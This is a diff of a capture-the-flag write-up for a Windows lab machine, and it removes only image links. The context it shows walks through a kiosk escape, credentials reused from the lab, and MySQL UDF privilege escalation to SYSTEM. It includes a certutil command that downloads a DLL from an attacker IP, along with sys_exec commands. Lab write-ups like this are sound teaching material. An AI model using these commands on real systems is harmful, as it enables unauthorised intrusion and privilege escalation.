@@ -12,8 +12,6 @@ This machine is a Windows target that chains together web enumeration, credentia
 nmap -sC -sV -oN touch.nmap <TARGET_IP>
 ```
 
-![[Pasted image 20261005005016.png]]
-
 Key open ports:
 
 | Port     | Service                               | Notes                         |
@@ -37,8 +35,6 @@ Windows Remote Management is the Microsoft implementation of WS-Management, a SO
 ---
 
 ## 2. Web Application Enumeration
-
-![[Pasted image 20261005013123.png]]
 
 The HTTP service on port 80 presents what appears to be a device management panel — a "Nexion DeviceHub DH-100" interface.
 
@@ -72,15 +68,11 @@ We log in using this serial number as a badge number, which grants us access.
 
 ## 3. Credential Discovery
 
-![[Pasted image 20261012142503.png]]
-
 Inside the application we find credentials — likely for RDP:
 
 ```
 Jenny Crawford / KS7X2M
 ```
-
-![[Pasted image 20261012143027.png]]
 
 These credentials also appear in context from a previous machine in the chain ("Layover"), confirming they are reused across the scenario.
 
@@ -90,11 +82,7 @@ These credentials also appear in context from a previous machine in the chain ("
 
 ## 4. Kiosk Escape — The Print-to-PDF Trick
 
-![[Pasted image 20261012143728.png]]
-
 Inside the web application, an action (turning off the passport scanner) triggers an error that redirects us to a browser running in what is essentially a **kiosk mode** — a restricted browser session that prevents the user from navigating elsewhere.
-
-![[Pasted image 20261012143714.png]]
 
 ### The escape technique
 
@@ -113,13 +101,9 @@ The kiosk restriction lives entirely within the browser's rendering engine and e
 
 This technique generalizes: any dialog that calls the Windows shell file picker (save dialogs, open dialogs, "attach file" prompts) can potentially be abused the same way.
 
-![[Pasted image 20261012144233.png]]
-
 ---
 
 ## 5. Flag 1 — User Flag
-
-![[Pasted image 20261012144320.png]]
 
 With the kiosk-spawned PowerShell and the credentials `Jenny Crawford / KS7X2M`, we gain access and find the user flag.
 
@@ -139,8 +123,6 @@ Get-Process
 netstat -ano
 ```
 
-![[Pasted image 20261012155414.png]]
-
 MySQL is running locally. This alone is interesting because:
 
 - MySQL often runs as a high-privilege account on Windows (`NT AUTHORITY\SYSTEM` or a dedicated service account).
@@ -148,15 +130,11 @@ MySQL is running locally. This alone is interesting because:
 
 ### 6b. Getting MySQL Credentials
 
-![[Pasted image 20261012172829.png]]
-
 We find MySQL credentials stored somewhere accessible to our current user (configuration files, application source code, environment variables, etc.):
 
 ```
 root / HTB@irw4ys_DB!2026
 ```
-
-![[Pasted image 20261012230952.png]]
 
 This is a common finding: application code or config files frequently store database credentials in cleartext.
 
@@ -169,8 +147,6 @@ Along the way, we also found a `htb_staff.ibd` file (a MySQL InnoDB tablespace f
 Nothing useful came of it — the credentials were found elsewhere. But knowing about `.ibd` files is worth noting: InnoDB stores each table's data in a `.ibd` file, and `ibd2sdi` can extract the table schema (column names, types) from it even without a running MySQL instance. In other scenarios this technique can recover sensitive schema information offline.
 
 ### 6c. Checking the Plugin Directory ACL — Windows ACLs and `icacls`
-
-![[Pasted image 20261012231458.png]]
 
 Before we can load a UDF, we need to drop a DLL into MySQL's plugin directory (`C:\MySQL\lib\plugin\`). This requires write permission.
 
@@ -278,8 +254,6 @@ On the target, we use `certutil` to download it:
 certutil -urlcache -split -f http://10.10.15.101/lib_mysqludf_sys_64.dll C:\MySQL\lib\plugin\lib_mysqludf_sys_64.dll
 ```
 
-![[Pasted image 20261012234550.png]]
-
 **What is `certutil`?**  
 `certutil.exe` is a Windows built-in tool for certificate management. The `-urlcache -split -f` flags repurpose it as a file downloader — a classic **living-off-the-land (LotL)** technique. Because `certutil` is a signed Microsoft binary, it is trusted by default and historically overlooked by endpoint defenses. Modern EDR solutions do flag this usage pattern, but it works on unmonitored targets.
 
@@ -307,8 +281,6 @@ DROP FUNCTION sys_exec;
 
 ### 6h. Confirming SYSTEM Execution
 
-![[Pasted image 20261012235309.png]]
-
 ```batch
 C:\MySQL\bin\mysql.exe -u root -p"HTB@irw4ys_DB!2026" -e "SELECT sys_exec('whoami > C:\\Windows\\Temp\\whoami.txt');"
 type C:\Windows\Temp\whoami.txt
@@ -317,8 +289,6 @@ type C:\Windows\Temp\whoami.txt
 Output: `nt authority\system` — arbitrary commands executing as the highest-privilege account on the machine.
 
 ### 6i. Reading the Root Flag
-
-![[Pasted image 20261012235857.png]]
 
 ```batch
 C:\MySQL\bin\mysql.exe -u root -p"HTB@irw4ys_DB!2026" -e "SELECT sys_eval('type C:\\Users\\Administrator\\Desktop\\root.txt');"
